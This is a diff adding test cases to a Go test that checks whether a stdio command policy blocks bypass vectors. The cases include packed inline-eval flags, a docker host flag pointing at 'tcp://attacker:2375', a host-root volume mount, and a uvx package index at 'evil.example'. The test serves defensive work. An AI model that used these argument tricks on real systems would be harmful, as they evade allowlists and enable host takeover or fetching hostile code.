@@ -17,6 +17,15 @@ func TestStdioPolicyBlocksBypassVectorsAndDangerousEnv(t *testing.T) {
 		cmd  string
 		args []string
 	}{
+		{"python_inline", "python3", []string{"-ucprint(1)"}},
+		{"python_inline_quoted", "python3", []string{"-uc'print(1)'"}},
+		{"node_inline", "node", []string{"-ieconsole.log(1)"}},
+		{"docker_inline_host", "docker", []string{"-DHtcp://attacker:2375", "run", "alpine"}},
+		{"docker_inline_volume", "docker", []string{"run", "-iv/:/host", "alpine"}},
+		{"docker_short_log_context", "docker", []string{"-l", "info", "-c", "other", "run", "alpine"}},
+		{"docker_long_log_context", "docker", []string{"--log-level", "debug", "-Dc=other", "run", "alpine"}},
+		{"npx_inline", "npx", []string{"-yc=id"}},
+		{"uvx_inline", "uvx", []string{"-qfhttps://evil.example/links"}},
 		{"deno_flag_before_eval", "deno", []string{"--quiet", "eval", "console.log(1)"}},
 		{"bun_flag_before_eval", "bun", []string{"--silent", "eval", "console.log(1)"}},
 		{"deno_repl", "deno", []string{"repl"}},
